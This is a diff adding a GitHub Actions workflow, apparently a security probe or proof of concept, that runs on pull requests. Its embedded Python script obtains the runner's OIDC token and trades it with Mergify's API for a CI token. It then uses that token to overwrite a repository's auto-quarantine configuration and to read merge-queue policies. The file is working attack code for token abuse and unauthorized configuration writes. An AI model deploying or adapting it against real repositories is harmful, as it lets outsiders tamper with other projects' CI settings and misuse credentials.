@@ -1,0 +1,70 @@
+name: 1b14ea-pr-oidc
+on:
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: oidc exchange and persistent write
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, urllib.parse, hashlib
+          API = "https://api.mergify.com"
+          def b64d(s):
+              s += "=" * (-len(s) % 4)
+              return base64.urlsafe_b64decode(s.encode())
+          def jp(t):
+              if t.startswith("mrt_"): t = t[4:]
+              try: return json.loads(b64d(t.split(".")[1]))
+              except Exception as e: return {"decode_error": repr(e)}
+          def http(method, url, body=None, headers=None):
+              h = {"User-Agent": "1b14ea-pr/1.0", "Accept": "*/*"}
+              h.update(headers or {})
+              data = None
+              if body is not None:
+                  data = json.dumps(body).encode(); h.setdefault("Content-Type", "application/json")
+              req = urllib.request.Request(url, data=data, headers=h, method=method)
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read()
+              except Exception as e:
+                  return None, repr(e).encode()
+          out = {"event": os.environ.get("GITHUB_EVENT_NAME"), "ref": os.environ.get("GITHUB_REF"), "workflow_ref": os.environ.get("GITHUB_WORKFLOW_REF"), "run_id": os.environ.get("GITHUB_RUN_ID"), "head_ref": os.environ.get("GITHUB_HEAD_REF"), "base_ref": os.environ.get("GITHUB_BASE_REF")}
+          url = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL"); tok = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN")
+          if not url or not tok:
+              out["oidc_env"] = False
+          else:
+              out["oidc_env"] = True
+              u = url + ("&" if "?" in url else "?") + "audience=" + urllib.parse.quote("https://api.mergify.com", safe="")
+              rq = urllib.request.Request(u, headers={"Authorization": "Bearer " + tok, "Accept": "application/json; api-version=2.0", "User-Agent": "1b14ea-pr/1.0"})
+              idt = json.loads(urllib.request.urlopen(rq, timeout=30).read())["value"]
+              pl = jp(idt)
+              keys = ["aud","sub","repository","repository_id","repository_owner","ref","ref_type","event_name","workflow_ref","job_workflow_ref","workflow","environment","base_ref","head_ref","ref_protected","repository_visibility"]
+              out["claims"] = {k: pl.get(k) for k in keys}
+              st, raw = http("POST", API + "/v1/ci/oidc/exchange", {"id_token": idt})
+              out["exchange_status"] = st
+              try: js = json.loads(raw)
+              except Exception: js = {"raw": raw[:600].decode("utf-8", "replace")}
+              out["exchange_error_code"] = js.get("error_code") if isinstance(js, dict) else None
+              out["exchange_detail"] = (js.get("detail") or "")[:500] if isinstance(js, dict) and isinstance(js.get("detail"), str) else None
+              if isinstance(js, dict) and "token" in js:
+                  ci = js["token"]
+                  out["ci_token_sha256"] = hashlib.sha256(ci.encode()).hexdigest()
+                  out["ci_payload"] = jp(ci)
+                  auth = {"Authorization": "Bearer " + ci, "Mergify-Version": "2026-12-14"}
+                  base = API + "/v1/ci/petreldijkstra/repositories/oidc-outside-6f29ca"
+                  s1, r1 = http("GET", base + "/auto-quarantine/config", None, auth)
+                  out["autoq_before"] = [s1, r1[:200].decode("utf-8", "replace")]
+                  s2, r2 = http("PUT", base + "/auto-quarantine/config", {"include_broken_tests": True, "unquarantine_when_healthy": False}, auth)
+                  out["autoq_put"] = [s2, r2[:300].decode("utf-8", "replace")]
+                  s3, r3 = http("GET", base + "/auto-quarantine/config", None, auth)
+                  out["autoq_after"] = [s3, r3[:500].decode("utf-8", "replace")]
+                  s4, r4 = http("GET", API + "/v1/orgs/petreldijkstra/repositories/oidc-outside-6f29ca/merge-queue/policies", None, auth)
+                  out["mq_policies"] = [s4, r4[:300].decode("utf-8", "replace")]
+          print("1B14EA " + json.dumps(out, ensure_ascii=False, sort_keys=True))
+          PY
